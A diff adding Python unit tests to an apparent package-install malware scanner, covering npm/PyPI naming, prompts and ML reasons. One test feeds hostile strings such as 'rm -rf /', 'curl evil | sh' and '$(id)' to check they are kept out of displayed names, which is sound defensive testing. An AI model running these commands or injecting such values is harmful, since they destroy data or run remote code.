@@ -556,5 +556,41 @@ class PlainInstallHook(unittest.TestCase):
         self.assertNotIn("note", other)
 
 
+class RegistryAndNames(unittest.TestCase):
+    """npm records name npm; local files show their file name; the user question reads as one sentence; ML reasons show."""
+
+    def test_npm_unscanned_and_failed_records_name_npm(self):
+        import install_parse as ip
+        from output import text_format as T
+        rec = R.unscanned_record(ip.parse_install_command("npm install http://example.com/foo.tgz", "/tmp").unscanned[0])
+        self.assertEqual(rec.get("ecosystem"), "npm")
+        text = T.popup_line(rec) + M.auto_summary_line(rec)
+        self.assertNotIn("PyPI", text)
+        failed = {"package": "nopkg-zz", "version": "", "ecosystem": "npm", "verdict": "NEEDS_HUMAN_REVIEW",
+                  "advice": {"failure_kind": "not_found"}, "evidence": [{"rule": "fetch_error"}], "coverage": {"analyzed": False}}
+        self.assertIn("not on npm", R.rule_description("scan_failed.not_found", failed))
+        self.assertIn("not on PyPI", R.rule_description("scan_failed.not_found", {**failed, "ecosystem": "pypi"}))
+        self.assertEqual(M.path_tree("during pip install: install script runs", ecosystem="npm")[0].strip(), "npm install")
+
+    def test_local_paths_show_the_file_name_and_hostile_text_stays_out(self):
+        self.assertEqual(M.display_name("./dist/evilpkg-0.1.tar.gz"), "evilpkg-0.1.tar.gz")
+        self.assertEqual(M.display_name("requests"), "requests")
+        for bad in ("bad; rm -rf /", "./x; curl evil | sh", "http://example.com/a.tar.gz", "./$(id)/a.tgz", "./"):
+            self.assertEqual(M.display_name(bad), "(name omitted)", bad)
+
+    def test_user_question_is_one_readable_sentence(self):
+        held = [{"package": "evilpkg", "version": "0.1", "verdict": "BLOCK", "advice": {}, "evidence": [{"rule": "decode_then_exec"}]}]
+        q = M.user_question(held)
+        self.assertEqual(q, "Run the install again and leave out evilpkg?")
+        self.assertNotIn("with without", q)
+
+    def test_ml_hold_names_the_models_reasons(self):
+        rec = {"package": "p", "ml_why": ["runs a script when installed", "18 place(s) with network access", "x"]}
+        line = R.rule_description("ml_score", rec)
+        self.assertIn("runs a script when installed; 18 place(s) with network access", line)
+        self.assertNotIn("; x", line)
+        self.assertEqual(R.rule_description("ml_score", {}), "the ML model rates it like known malicious packages")
+
+
 if __name__ == "__main__":
     unittest.main()
